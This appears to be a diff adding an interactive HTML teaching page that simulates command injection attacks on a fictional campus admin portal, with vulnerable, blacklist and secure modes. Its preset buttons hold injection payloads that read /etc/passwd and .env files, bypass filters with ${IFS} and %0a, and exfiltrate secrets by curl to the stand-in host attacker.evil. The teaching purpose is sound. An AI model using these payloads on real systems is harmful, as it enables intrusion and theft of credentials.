@@ -1,0 +1,2191 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Command Injection (CMDi) Security Lab — Interactive Classroom Demo</title>
+    <style>
+        /* =========================================================
+           DESIGN TOKENS & BASE STYLING (PURE CSS, NO CDNs)
+           ========================================================= */
+        :root {
+            --bg-app: #0b1120;
+            --bg-panel: #111827;
+            --bg-card: #1e293b;
+            --bg-input: #0f172a;
+            --border: #334155;
+            --border-subtle: #1f2937;
+            --text-main: #f1f5f9;
+            --text-muted: #94a3b8;
+            --text-dim: #64748b;
+
+            --accent-blue: #38bdf8;
+            --accent-indigo: #6366f1;
+            --accent-purple: #a855f7;
+            --danger: #ef4444;
+            --danger-bg: rgba(239, 68, 68, 0.14);
+            --danger-border: rgba(239, 68, 68, 0.45);
+            --success: #10b981;
+            --success-bg: rgba(16, 185, 129, 0.14);
+            --success-border: rgba(16, 185, 129, 0.45);
+            --warning: #f59e0b;
+            --warning-bg: rgba(245, 158, 11, 0.14);
+            --warning-border: rgba(245, 158, 11, 0.45);
+            --info: #3b82f6;
+            --info-bg: rgba(59, 130, 246, 0.15);
+            --info-border: rgba(59, 130, 246, 0.45);
+
+            --radius: 12px;
+            --radius-sm: 8px;
+            --font-sans: system-ui, -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+            --font-mono: ui-monospace, SFMono-Regular, Menlo, Monaco, Consolas, "Liberation Mono", monospace;
+        }
+
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+        }
+
+        body {
+            background-color: var(--bg-app);
+            color: var(--text-main);
+            font-family: var(--font-sans);
+            line-height: 1.5;
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+        }
+
+        /* =========================================================
+           1. TOP BAR (SECURITY MODES & RESET)
+           ========================================================= */
+        .topbar {
+            background: #0f172a;
+            border-bottom: 1px solid var(--border);
+            padding: 13px 20px;
+            position: sticky;
+            top: 0;
+            z-index: 30;
+            box-shadow: 0 4px 20px rgba(0, 0, 0, 0.35);
+        }
+
+        .topbar-inner {
+            max-width: 1480px;
+            margin: 0 auto;
+            display: flex;
+            flex-wrap: wrap;
+            align-items: center;
+            justify-content: space-between;
+            gap: 12px;
+        }
+
+        .brand {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+        }
+
+        .brand-icon {
+            width: 40px;
+            height: 40px;
+            border-radius: 10px;
+            background: linear-gradient(135deg, rgba(56, 189, 248, 0.2), rgba(99, 102, 241, 0.25));
+            border: 1px solid rgba(56, 189, 248, 0.4);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: var(--accent-blue);
+            flex-shrink: 0;
+            font-family: var(--font-mono);
+            font-weight: 800;
+            font-size: 1rem;
+        }
+
+        .brand h1 {
+            font-size: 1.12rem;
+            font-weight: 800;
+            letter-spacing: -0.01em;
+            color: #ffffff;
+        }
+
+        .brand p {
+            font-size: 0.78rem;
+            color: var(--text-muted);
+        }
+
+        .controls {
+            display: flex;
+            flex-wrap: wrap;
+            align-items: center;
+            gap: 10px;
+        }
+
+        .mode-group {
+            display: flex;
+            flex-wrap: wrap;
+            background: var(--bg-app);
+            padding: 4px;
+            border-radius: 10px;
+            border: 1px solid var(--border);
+            gap: 4px;
+        }
+
+        .btn {
+            font-family: var(--font-sans);
+            font-size: 0.8rem;
+            font-weight: 600;
+            border-radius: var(--radius-sm);
+            padding: 7px 12px;
+            border: 1px solid transparent;
+            cursor: pointer;
+            transition: all 0.16s ease;
+            display: inline-flex;
+            align-items: center;
+            gap: 6px;
+            color: var(--text-muted);
+            background: transparent;
+        }
+
+        .btn:hover {
+            color: #fff;
+            background: rgba(255, 255, 255, 0.06);
+        }
+
+        .btn-mode-vuln.active {
+            background: #dc2626;
+            color: #fff;
+            box-shadow: 0 2px 10px rgba(220, 38, 38, 0.35);
+        }
+
+        .btn-mode-black.active {
+            background: #d97706;
+            color: #fff;
+            box-shadow: 0 2px 10px rgba(217, 119, 6, 0.35);
+        }
+
+        .btn-mode-safe.active {
+            background: #059669;
+            color: #fff;
+            box-shadow: 0 2px 10px rgba(5, 150, 105, 0.35);
+        }
+
+        .btn-reset {
+            background: var(--bg-card);
+            border: 1px solid var(--border);
+            color: var(--text-main);
+        }
+
+        .btn-reset:hover {
+            background: #273549;
+            border-color: #475569;
+        }
+
+        /* Status bar below header */
+        .mode-banner {
+            background: #131c2e;
+            border-bottom: 1px solid var(--border-subtle);
+            padding: 8px 20px;
+            font-size: 0.82rem;
+        }
+
+        .mode-banner-inner {
+            max-width: 1480px;
+            margin: 0 auto;
+            display: flex;
+            flex-wrap: wrap;
+            align-items: center;
+            justify-content: space-between;
+            gap: 10px;
+        }
+
+        .mode-pill {
+            display: inline-flex;
+            align-items: center;
+            gap: 6px;
+            padding: 3px 10px;
+            border-radius: 999px;
+            font-size: 0.75rem;
+            font-weight: 700;
+            font-family: var(--font-mono);
+        }
+
+        .pill-danger { background: var(--danger-bg); color: #fca5a5; border: 1px solid var(--danger-border); }
+        .pill-warning { background: var(--warning-bg); color: #fcd34d; border: 1px solid var(--warning-border); }
+        .pill-success { background: var(--success-bg); color: #6ee7b7; border: 1px solid var(--success-border); }
+
+        /* =========================================================
+           MAIN LAYOUT (2 COLUMNS)
+           ========================================================= */
+        .main {
+            max-width: 1480px;
+            width: 100%;
+            margin: 0 auto;
+            padding: 18px 20px;
+            display: grid;
+            grid-template-columns: minmax(0, 1.06fr) minmax(0, 0.94fr);
+            gap: 18px;
+            flex: 1;
+        }
+
+        @media (max-width: 1080px) {
+            .main { grid-template-columns: 1fr; }
+        }
+
+        .col-stack {
+            display: flex;
+            flex-direction: column;
+            gap: 18px;
+            min-width: 0;
+        }
+
+        .panel {
+            background: var(--bg-panel);
+            border: 1px solid var(--border);
+            border-radius: var(--radius);
+            display: flex;
+            flex-direction: column;
+            overflow: hidden;
+            box-shadow: 0 8px 30px rgba(0, 0, 0, 0.25);
+        }
+
+        .panel-header {
+            padding: 12px 16px;
+            background: rgba(30, 41, 59, 0.7);
+            border-bottom: 1px solid var(--border);
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            gap: 10px;
+            flex-wrap: wrap;
+        }
+
+        .panel-title {
+            font-size: 0.92rem;
+            font-weight: 700;
+            color: #fff;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+        }
+
+        .endpoint-badge {
+            font-family: var(--font-mono);
+            font-size: 0.73rem;
+            padding: 3px 8px;
+            border-radius: 6px;
+            background: var(--bg-input);
+            border: 1px solid var(--border);
+            color: var(--accent-blue);
+        }
+
+        .panel-body {
+            padding: 16px;
+            display: flex;
+            flex-direction: column;
+            gap: 14px;
+        }
+
+        /* =========================================================
+           TABS
+           ========================================================= */
+        .tabs-bar {
+            display: flex;
+            flex-wrap: wrap;
+            background: rgba(15, 23, 42, 0.92);
+            border-bottom: 1px solid var(--border);
+            padding: 0 10px;
+            gap: 4px;
+        }
+
+        .tab-btn {
+            background: transparent;
+            border: none;
+            border-bottom: 2px solid transparent;
+            color: var(--text-muted);
+            font-family: var(--font-sans);
+            font-size: 0.8rem;
+            font-weight: 600;
+            padding: 11px 12px;
+            cursor: pointer;
+            display: inline-flex;
+            align-items: center;
+            gap: 6px;
+            transition: all 0.15s ease;
+        }
+
+        .tab-btn:hover { color: #fff; }
+
+        .tab-btn.active {
+            color: var(--accent-blue);
+            border-bottom-color: var(--accent-blue);
+        }
+
+        .tab-badge {
+            background: #ef4444;
+            color: #fff;
+            font-size: 0.67rem;
+            font-weight: 800;
+            padding: 1px 6px;
+            border-radius: 999px;
+            display: none;
+        }
+
+        .tab-badge.visible { display: inline-block; }
+
+        .tab-content { display: none; }
+        .tab-content.active { display: block; }
+
+        /* =========================================================
+           FORMS & PRESETS
+           ========================================================= */
+        .section-label {
+            font-size: 0.74rem;
+            font-weight: 700;
+            text-transform: uppercase;
+            letter-spacing: 0.05em;
+            color: var(--text-muted);
+            margin-bottom: 7px;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            gap: 8px;
+        }
+
+        .preset-row {
+            display: flex;
+            flex-wrap: wrap;
+            gap: 7px;
+            margin-bottom: 12px;
+        }
+
+        .preset-chip {
+            background: var(--bg-card);
+            border: 1px solid var(--border);
+            border-radius: 8px;
+            padding: 6px 10px;
+            font-size: 0.76rem;
+            font-weight: 600;
+            color: var(--text-main);
+            cursor: pointer;
+            transition: all 0.15s ease;
+            font-family: var(--font-sans);
+        }
+
+        .preset-chip:hover {
+            border-color: var(--accent-blue);
+            background: #243247;
+        }
+
+        .preset-chip.safe-chip {
+            border-color: rgba(16, 185, 129, 0.4);
+            color: #a7f3d0;
+        }
+
+        .preset-chip.danger-chip {
+            border-color: rgba(239, 68, 68, 0.45);
+            color: #fecaca;
+        }
+
+        .preset-chip.danger-chip:hover {
+            border-color: var(--danger);
+            background: rgba(239, 68, 68, 0.16);
+        }
+
+        .preset-chip.bypass-chip {
+            border-color: rgba(245, 158, 11, 0.5);
+            color: #fde68a;
+        }
+
+        .preset-chip.bypass-chip:hover {
+            border-color: var(--warning);
+            background: rgba(245, 158, 11, 0.16);
+        }
+
+        .preset-chip.purple-chip {
+            border-color: rgba(168, 85, 247, 0.5);
+            color: #e9d5ff;
+        }
+
+        .preset-chip.purple-chip:hover {
+            border-color: var(--accent-purple);
+            background: rgba(168, 85, 247, 0.16);
+        }
+
+        .field-label {
+            display: block;
+            font-size: 0.78rem;
+            font-weight: 600;
+            color: #cbd5e1;
+            margin-bottom: 5px;
+        }
+
+        .text-input {
+            width: 100%;
+            background: var(--bg-input);
+            border: 1px solid var(--border);
+            border-radius: var(--radius-sm);
+            padding: 9px 12px;
+            color: #fff;
+            font-family: var(--font-mono);
+            font-size: 0.84rem;
+            outline: none;
+            transition: border-color 0.15s;
+            resize: vertical;
+        }
+
+        .text-input:focus {
+            border-color: var(--accent-blue);
+            box-shadow: 0 0 0 2px rgba(56, 189, 248, 0.18);
+        }
+
+        .btn-submit {
+            width: 100%;
+            margin-top: 10px;
+            padding: 10px 16px;
+            border-radius: 9px;
+            border: none;
+            background: linear-gradient(135deg, #0284c7, #4f46e5);
+            color: #fff;
+            font-size: 0.88rem;
+            font-weight: 700;
+            cursor: pointer;
+            box-shadow: 0 4px 14px rgba(2, 132, 199, 0.3);
+            transition: filter 0.15s, transform 0.1s;
+        }
+
+        .btn-submit:hover { filter: brightness(1.08); }
+        .btn-submit:active { transform: scale(0.99); }
+        .btn-submit:disabled { opacity: 0.55; cursor: not-allowed; }
+
+        /* =========================================================
+           3. LIVE SHELL COMMAND VISUALIZER
+           ========================================================= */
+        .shell-viz-box {
+            background: #060b16;
+            border: 1px solid var(--border);
+            border-radius: 10px;
+            padding: 14px;
+            font-family: var(--font-mono);
+            font-size: 0.83rem;
+            line-height: 1.75;
+            word-break: break-word;
+            white-space: pre-wrap;
+        }
+
+        .sh-prefix { color: #64748b; }
+        .sh-base { color: #7dd3fc; font-weight: 700; }
+        .sh-safe-arg {
+            background: rgba(16, 185, 129, 0.16);
+            color: #6ee7b7;
+            padding: 1px 5px;
+            border-radius: 4px;
+            border-bottom: 1px dashed rgba(16, 185, 129, 0.5);
+        }
+        .sh-inject {
+            background: rgba(239, 68, 68, 0.26);
+            color: #fca5a5;
+            padding: 2px 5px;
+            border-radius: 4px;
+            border: 1px solid rgba(239, 68, 68, 0.6);
+            font-weight: 700;
+        }
+        .sh-comment {
+            color: #64748b;
+            text-decoration: line-through;
+            background: rgba(100, 116, 139, 0.15);
+            padding: 1px 4px;
+            border-radius: 4px;
+        }
+
+        .inline-tag {
+            display: inline-block;
+            font-family: var(--font-sans);
+            font-size: 0.63rem;
+            font-weight: 800;
+            text-transform: uppercase;
+            letter-spacing: 0.04em;
+            padding: 1px 5px;
+            border-radius: 4px;
+            margin-left: 4px;
+            vertical-align: middle;
+        }
+        .tag-inject { background: #dc2626; color: #fff; }
+        .tag-ignored { background: #334155; color: #cbd5e1; text-decoration: none; }
+
+        .legend-row {
+            display: flex;
+            flex-wrap: wrap;
+            gap: 12px;
+            font-size: 0.73rem;
+            color: var(--text-muted);
+            margin-top: 8px;
+        }
+
+        .legend-item { display: inline-flex; align-items: center; gap: 5px; }
+        .dot { width: 9px; height: 9px; border-radius: 3px; display: inline-block; }
+
+        .blacklist-preview {
+            margin-top: 10px;
+            padding: 10px 12px;
+            border-radius: 8px;
+            background: var(--warning-bg);
+            border: 1px solid var(--warning-border);
+            font-size: 0.79rem;
+        }
+
+        .execve-card {
+            background: #060b16;
+            border: 1px solid var(--success-border);
+            border-radius: 9px;
+            padding: 12px 14px;
+            font-family: var(--font-mono);
+            font-size: 0.81rem;
+        }
+
+        .execve-title {
+            font-family: var(--font-sans);
+            font-size: 0.72rem;
+            font-weight: 800;
+            text-transform: uppercase;
+            color: #6ee7b7;
+            margin-bottom: 6px;
+        }
+
+        .argv-pill {
+            display: inline-block;
+            background: rgba(56, 189, 248, 0.14);
+            border: 1px solid rgba(56, 189, 248, 0.35);
+            color: #e0f2fe;
+            padding: 2px 7px;
+            border-radius: 5px;
+            margin: 2px 3px 2px 0;
+        }
+
+        .argv-pill.user-arg {
+            background: rgba(16, 185, 129, 0.16);
+            border-color: var(--success-border);
+            color: #a7f3d0;
+        }
+
+        /* =========================================================
+           APPLICATION OUTPUT & TIMER BAR (BLIND)
+           ========================================================= */
+        .result-box {
+            background: var(--bg-input);
+            border: 1px solid var(--border);
+            border-radius: 9px;
+            padding: 13px;
+            font-size: 0.84rem;
+        }
+
+        .alert-card {
+            border-radius: 8px;
+            padding: 11px 13px;
+            border: 1px solid var(--border);
+        }
+
+        .alert-success { background: var(--success-bg); border-color: var(--success-border); color: #d1fae5; }
+        .alert-danger { background: var(--danger-bg); border-color: var(--danger-border); color: #fee2e2; }
+        .alert-warning { background: var(--warning-bg); border-color: var(--warning-border); color: #fef3c7; }
+        .alert-info { background: var(--info-bg); border-color: var(--info-border); color: #dbeafe; }
+
+        .timer-box {
+            margin-top: 10px;
+            padding: 10px 12px;
+            border-radius: 8px;
+            background: rgba(168, 85, 247, 0.12);
+            border: 1px solid rgba(168, 85, 247, 0.4);
+        }
+
+        .timer-track {
+            width: 100%;
+            height: 10px;
+            background: #0f172a;
+            border-radius: 999px;
+            overflow: hidden;
+            margin-top: 7px;
+            border: 1px solid var(--border);
+        }
+
+        .timer-fill {
+            height: 100%;
+            width: 0%;
+            background: linear-gradient(90deg, #38bdf8, #a855f7);
+            transition: width 0.08s linear;
+        }
+
+        /* =========================================================
+           RIGHT PANEL: TERMINAL, TRACE, VFS, OOB, CODE
+           ========================================================= */
+        .terminal-box {
+            background: #050811;
+            border: 1px solid #334155;
+            border-radius: 9px;
+            overflow: hidden;
+            margin-bottom: 14px;
+        }
+
+        .terminal-head {
+            padding: 7px 12px;
+            background: #1e293b;
+            border-bottom: 1px solid #334155;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            font-family: var(--font-mono);
+            font-size: 0.74rem;
+            color: var(--text-muted);
+        }
+
+        .terminal-body {
+            padding: 12px;
+            font-family: var(--font-mono);
+            font-size: 0.78rem;
+            line-height: 1.55;
+            color: #e2e8f0;
+            white-space: pre-wrap;
+            word-break: break-word;
+            max-height: 230px;
+            overflow-y: auto;
+        }
+
+        .step-list {
+            display: flex;
+            flex-direction: column;
+            gap: 9px;
+        }
+
+        .step-item {
+            border-radius: 9px;
+            padding: 10px 12px;
+            border: 1px solid var(--border);
+            background: var(--bg-input);
+            display: flex;
+            gap: 10px;
+            align-items: flex-start;
+        }
+
+        .step-item.safe { border-left: 4px solid var(--success); background: rgba(16, 185, 129, 0.06); }
+        .step-item.vuln { border-left: 4px solid var(--danger); background: rgba(239, 68, 68, 0.09); }
+        .step-item.blocked { border-left: 4px solid var(--info); background: rgba(59, 130, 246, 0.09); }
+        .step-item.warn { border-left: 4px solid var(--warning); background: rgba(245, 158, 11, 0.08); }
+
+        .step-num {
+            width: 22px;
+            height: 22px;
+            border-radius: 50%;
+            background: var(--bg-card);
+            border: 1px solid var(--border);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 0.72rem;
+            font-weight: 800;
+            flex-shrink: 0;
+            color: #fff;
+        }
+
+        .step-title { font-size: 0.82rem; font-weight: 700; color: #fff; }
+        .step-desc { font-size: 0.77rem; color: var(--text-muted); margin-top: 2px; }
+        .step-code {
+            display: inline-block;
+            margin-top: 4px;
+            font-family: var(--font-mono);
+            font-size: 0.72rem;
+            background: rgba(0, 0, 0, 0.35);
+            padding: 3px 7px;
+            border-radius: 5px;
+            color: #cbd5e1;
+            word-break: break-all;
+        }
+
+        /* VFS */
+        .vfs-item {
+            background: var(--bg-input);
+            border: 1px solid var(--border);
+            border-radius: 9px;
+            padding: 10px 12px;
+            margin-bottom: 9px;
+            transition: all 0.2s ease;
+        }
+
+        .vfs-item.leaked {
+            border-color: var(--danger);
+            background: rgba(127, 29, 29, 0.2);
+        }
+
+        .vfs-item.created {
+            border-color: var(--warning);
+            background: rgba(120, 53, 15, 0.22);
+        }
+
+        .vfs-top {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            gap: 8px;
+            flex-wrap: wrap;
+        }
+
+        .vfs-path {
+            font-family: var(--font-mono);
+            font-size: 0.8rem;
+            font-weight: 700;
+            color: var(--accent-blue);
+            cursor: pointer;
+        }
+
+        .vfs-badge-leak {
+            background: #dc2626;
+            color: #fff;
+            font-size: 0.66rem;
+            font-weight: 800;
+            padding: 2px 7px;
+            border-radius: 999px;
+        }
+
+        .vfs-badge-created {
+            background: #d97706;
+            color: #fff;
+            font-size: 0.66rem;
+            font-weight: 800;
+            padding: 2px 7px;
+            border-radius: 999px;
+        }
+
+        .vfs-content {
+            display: none;
+            margin-top: 8px;
+            padding: 9px 11px;
+            background: #050811;
+            border: 1px solid var(--border-subtle);
+            border-radius: 6px;
+            font-family: var(--font-mono);
+            font-size: 0.74rem;
+            color: #cbd5e1;
+            white-space: pre-wrap;
+            word-break: break-word;
+        }
+
+        .vfs-content.open { display: block; }
+
+        /* OOB Server */
+        .oob-entry {
+            padding: 10px 12px;
+            border-radius: 8px;
+            background: rgba(239, 68, 68, 0.12);
+            border: 1px solid var(--danger-border);
+            margin-bottom: 9px;
+            font-family: var(--font-mono);
+            font-size: 0.76rem;
+        }
+
+        /* Code & Mitigation */
+        .lang-tabs {
+            display: flex;
+            flex-wrap: wrap;
+            gap: 6px;
+            margin-bottom: 12px;
+        }
+
+        .lang-btn {
+            padding: 6px 11px;
+            border-radius: 7px;
+            border: 1px solid var(--border);
+            background: var(--bg-card);
+            color: var(--text-muted);
+            font-size: 0.76rem;
+            font-weight: 700;
+            cursor: pointer;
+        }
+
+        .lang-btn.active {
+            background: var(--accent-indigo);
+            border-color: var(--accent-indigo);
+            color: #fff;
+        }
+
+        .code-compare {
+            display: grid;
+            grid-template-columns: 1fr;
+            gap: 12px;
+        }
+
+        .code-card {
+            background: var(--bg-input);
+            border: 1px solid var(--border);
+            border-radius: 9px;
+            overflow: hidden;
+        }
+
+        .code-card-head {
+            padding: 8px 12px;
+            background: var(--bg-card);
+            border-bottom: 1px solid var(--border);
+            font-size: 0.78rem;
+            font-weight: 700;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+
+        .code-block {
+            padding: 11px 13px;
+            font-family: var(--font-mono);
+            font-size: 0.74rem;
+            line-height: 1.55;
+            overflow-x: auto;
+            white-space: pre;
+            color: #e2e8f0;
+        }
+
+        .c-bad { color: #fca5a5; }
+        .c-good { color: #6ee7b7; }
+        .c-comm { color: #64748b; }
+
+        .btn-mini {
+            font-size: 0.71rem;
+            padding: 3px 8px;
+            border-radius: 6px;
+            background: var(--bg-card);
+            border: 1px solid var(--border);
+            color: var(--text-main);
+            cursor: pointer;
+            font-weight: 600;
+        }
+
+        .btn-mini:hover { border-color: var(--accent-blue); color: #fff; }
+
+        /* Toast */
+        .toast {
+            position: fixed;
+            bottom: 18px;
+            right: 18px;
+            background: #1e293b;
+            color: #fff;
+            border: 1px solid var(--accent-blue);
+            padding: 9px 15px;
+            border-radius: 9px;
+            font-size: 0.82rem;
+            font-weight: 600;
+            box-shadow: 0 10px 25px rgba(0, 0, 0, 0.45);
+            z-index: 50;
+            opacity: 0;
+            pointer-events: none;
+            transform: translateY(10px);
+            transition: all 0.2s ease;
+        }
+
+        .toast.show { opacity: 1; transform: translateY(0); }
+    </style>
+</head>
+<body>
+
+    <!-- 1. TOP BAR WITH 3 LIVE SECURITY MODES & RESET -->
+    <header class="topbar">
+        <div class="topbar-inner">
+            <div class="brand">
+                <div class="brand-icon" aria-hidden="true">&gt;_</div>
+                <div>
+                    <h1>Command Injection (CMDi) Security Lab</h1>
+                    <p>Interactive Demonstration — CampusOps Admin Portal (Website Security)</p>
+                </div>
+            </div>
+
+            <div class="controls">
+                <div class="mode-group" role="group" aria-label="Security Mode">
+                    <button id="btn-mode-vulnerable" class="btn btn-mode-vuln active" onclick="setMode('vulnerable')">
+                        1. Vulnerable (shell=True)
+                    </button>
+                    <button id="btn-mode-blacklist" class="btn btn-mode-black" onclick="setMode('blacklist')">
+                        2. Partial Fix (Naive Blacklist)
+                    </button>
+                    <button id="btn-mode-safe" class="btn btn-mode-safe" onclick="setMode('safe')">
+                        3. Secure (shell=False + Allowlist / OWASP)
+                    </button>
+                </div>
+                <button class="btn btn-reset" onclick="resetLab()">↺ Reset Lab</button>
+            </div>
+        </div>
+    </header>
+
+    <!-- ACTIVE MODE INFO BAR -->
+    <div class="mode-banner">
+        <div class="mode-banner-inner">
+            <div id="mode-description"></div>
+            <div id="mode-pill" class="mode-pill pill-danger">/bin/sh -c (shell=True)</div>
+        </div>
+    </div>
+
+    <!-- MAIN CONTENT -->
+    <main class="main">
+
+        <!-- LEFT COLUMN: 3 SCENARIOS + LIVE SHELL VISUALIZER -->
+        <div class="col-stack">
+
+            <!-- 2. SCENARIO TABS -->
+            <section class="panel">
+                <div class="panel-header">
+                    <div class="panel-title">CampusOps — Web Application with OS Calls</div>
+                    <span id="active-endpoint" class="endpoint-badge">POST /api/ping</span>
+                </div>
+
+                <div class="tabs-bar" role="tablist">
+                    <button id="scen-btn-ping" class="tab-btn active" onclick="switchScenario('ping')">
+                        1. Network Diagnostics (Ping)
+                    </button>
+                    <button id="scen-btn-grep" class="tab-btn" onclick="switchScenario('grep')">
+                        2. Log Search (grep — Quotes)
+                    </button>
+                    <button id="scen-btn-backup" class="tab-btn" onclick="switchScenario('backup')">
+                        3. Background Backup (Blind CMDi)
+                    </button>
+                </div>
+
+                <div class="panel-body">
+                    <!-- SCENARIO 1: PING -->
+                    <div id="scen-ping" class="tab-content active">
+                        <div class="section-label">
+                            <span>Presets — Base command: <code>ping -c 2 &lt;input&gt;</code></span>
+                        </div>
+                        <div class="preset-row">
+                            <button class="preset-chip safe-chip" onclick="applyPreset('ping', '8.8.8.8')">Normal (8.8.8.8)</button>
+                            <button class="preset-chip danger-chip" onclick="applyPreset('ping', '8.8.8.8; id; whoami')">Direct Attack (; id; whoami)</button>
+                            <button class="preset-chip danger-chip" onclick="applyPreset('ping', '127.0.0.1 && cat /etc/passwd')">Read Files (&& cat)</button>
+                            <button class="preset-chip danger-chip" onclick="applyPreset('ping', '8.8.8.8 | cat /app/.env')">Leak Secrets (| .env)</button>
+                            <button class="preset-chip bypass-chip" onclick="applyPreset('ping', '8.8.8.8$(nl${IFS}/app/.en?)')">Blacklist Bypass ($(nl${IFS}))</button>
+                            <button class="preset-chip bypass-chip" onclick="applyPreset('ping', '8.8.8.8%0ahead${IFS}/etc/passw?')">Blacklist Bypass 2 (%0a + head)</button>
+                        </div>
+                        <form onsubmit="executeActiveScenario(event)">
+                            <label class="field-label" for="input-ping">IP address or hostname (tip: <code>%0a</code> or Enter acts as a newline)</label>
+                            <textarea id="input-ping" class="text-input" rows="2" oninput="updateLiveVisualizer()">8.8.8.8</textarea>
+                            <button id="btn-run-ping" type="submit" class="btn-submit">▶ Run Network Diagnostics</button>
+                        </form>
+                    </div>
+
+                    <!-- SCENARIO 2: GREP -->
+                    <div id="scen-grep" class="tab-content">
+                        <div class="section-label">
+                            <span>Presets — Base command: <code>grep -i "&lt;input&gt;" /var/log/auth.log</code></span>
+                        </div>
+                        <div class="preset-row">
+                            <button class="preset-chip safe-chip" onclick="applyPreset('grep', 'Failed')">Normal (Failed)</button>
+                            <button class="preset-chip danger-chip" onclick="applyPreset('grep', 'Failed&quot;; cat /app/config/db.yml #')">Quote Breakout (&quot;; cat ... #)</button>
+                            <button class="preset-chip bypass-chip" onclick="applyPreset('grep', '$(whoami)')">Subshell in quotes: $(whoami)</button>
+                            <button class="preset-chip bypass-chip" onclick="applyPreset('grep', '$(head${IFS}/app/.en?)')">Bypass in quotes: $(head${IFS}/app/.en?)</button>
+                        </div>
+                        <form onsubmit="executeActiveScenario(event)">
+                            <label class="field-label" for="input-grep">Search term in <code>/var/log/auth.log</code> (wrapped in double quotes <code>"..."</code>)</label>
+                            <input id="input-grep" class="text-input" type="text" value="Failed" oninput="updateLiveVisualizer()">
+                            <button id="btn-run-grep" type="submit" class="btn-submit">▶ Search auth.log</button>
+                        </form>
+                    </div>
+
+                    <!-- SCENARIO 3: BACKUP (BLIND CMDI) -->
+                    <div id="scen-backup" class="tab-content">
+                        <div class="section-label">
+                            <span>Presets — Base command: <code>tar -czf /tmp/backup.tar.gz /app/docs/&lt;input&gt;</code></span>
+                        </div>
+                        <div class="preset-row">
+                            <button class="preset-chip safe-chip" onclick="applyPreset('backup', 'exams.csv')">Normal (exams.csv)</button>
+                            <button class="preset-chip purple-chip" onclick="applyPreset('backup', 'exams.csv; sleep 3')">Time-Based Blind (; sleep 3)</button>
+                            <button class="preset-chip danger-chip" onclick="applyPreset('backup', 'exams.csv; id > /var/www/public/pwn.txt')">Redirect to Webroot (&gt; pwn.txt)</button>
+                            <button class="preset-chip danger-chip" onclick="applyPreset('backup', 'exams.csv; curl http://attacker.evil/exfil?secret=$(cat /app/.env)')">OOB Exfiltration (curl .env)</button>
+                            <button class="preset-chip bypass-chip" onclick="applyPreset('backup', 'exams.csv$(curl${IFS}http://attacker.evil/exfil?user=$(whoami))')">Blind Blacklist Bypass</button>
+                        </div>
+                        <form onsubmit="executeActiveScenario(event)">
+                            <label class="field-label" for="input-backup">Filename in <code>/app/docs/</code> (Blind: application NEVER shows stdout!)</label>
+                            <input id="input-backup" class="text-input" type="text" value="exams.csv" oninput="updateLiveVisualizer()">
+                            <button id="btn-run-backup" type="submit" class="btn-submit">▶ Start Background Backup</button>
+                        </form>
+                    </div>
+
+                    <!-- APPLICATION OUTPUT -->
+                    <div class="result-box">
+                        <div class="section-label" style="margin-bottom:6px;">
+                            <span>Application Response (what the user sees in the browser)</span>
+                            <span id="response-time-badge" style="font-family:var(--font-mono);color:var(--accent-blue);">0 ms</span>
+                        </div>
+                        <div id="app-output" style="color:var(--text-muted);">
+                            Choose a preset or type a command and click the execute button.
+                        </div>
+                        <!-- Timer bar for Blind CMDi / sleep -->
+                        <div id="blind-timer-box" class="timer-box" style="display:none;">
+                            <div style="display:flex;justify-content:space-between;font-size:0.78rem;font-weight:700;color:#e9d5ff;">
+                                <span id="blind-timer-label">⏱️ Server waiting for OS command (sleep)...</span>
+                                <span id="blind-timer-ms">0 ms</span>
+                            </div>
+                            <div class="timer-track">
+                                <div id="blind-timer-fill" class="timer-fill"></div>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </section>
+
+            <!-- 3. LIVE SHELL COMMAND VISUALIZER -->
+            <section class="panel">
+                <div class="panel-header">
+                    <div class="panel-title">Live Shell Command Visualizer (Real-time as you type)</div>
+                    <span id="viz-badge" class="endpoint-badge">/bin/sh -c</span>
+                </div>
+                <div class="panel-body">
+                    <div id="shell-visualizer"></div>
+                </div>
+            </section>
+
+        </div>
+
+        <!-- RIGHT COLUMN: 4 INSPECTOR TABS -->
+        <section class="panel" style="min-height: 640px;">
+            <div class="panel-header">
+                <div class="panel-title">Under the Hood — Linux Server &amp; Inspector</div>
+                <span class="endpoint-badge">www-data@campus-ops</span>
+            </div>
+
+            <div class="tabs-bar" role="tablist">
+                <button id="right-btn-trace" class="tab-btn active" onclick="switchRightTab('trace')">
+                    1. Terminal &amp; Trace
+                </button>
+                <button id="right-btn-vfs" class="tab-btn" onclick="switchRightTab('vfs')">
+                    2. Filesystem (/)
+                    <span id="badge-vfs" class="tab-badge">0</span>
+                </button>
+                <button id="right-btn-oob" class="tab-btn" onclick="switchRightTab('oob')">
+                    3. OOB (attacker.evil)
+                    <span id="badge-oob" class="tab-badge">0</span>
+                </button>
+                <button id="right-btn-code" class="tab-btn" onclick="switchRightTab('code')">
+                    4. Secure Code (OWASP)
+                </button>
+            </div>
+
+            <!-- TAB 1: TERMINAL & EXECUTION TRACE -->
+            <div id="right-trace" class="tab-content active" style="padding:16px;overflow-y:auto;">
+                <div class="terminal-box">
+                    <div class="terminal-head">
+                        <span>Server OS Output (stdout / stderr)</span>
+                        <span id="exit-code-label">exit code: -</span>
+                    </div>
+                    <div id="terminal-output" class="terminal-body" style="color:var(--text-dim);">www-data@campus-ops:/app$ # Waiting for command...</div>
+                </div>
+
+                <div class="section-label">Step-by-Step Execution Trace</div>
+                <div id="trace-steps" class="step-list">
+                    <div class="step-item safe">
+                        <div class="step-num">i</div>
+                        <div>
+                            <div class="step-title">Ready for demonstration</div>
+                            <div class="step-desc">Run a scenario on the left to see how the server validates input, parses it in <code>/bin/sh</code>, or passes it directly to <code>execve()</code>.</div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <!-- TAB 2: SERVER FILESYSTEM (/) -->
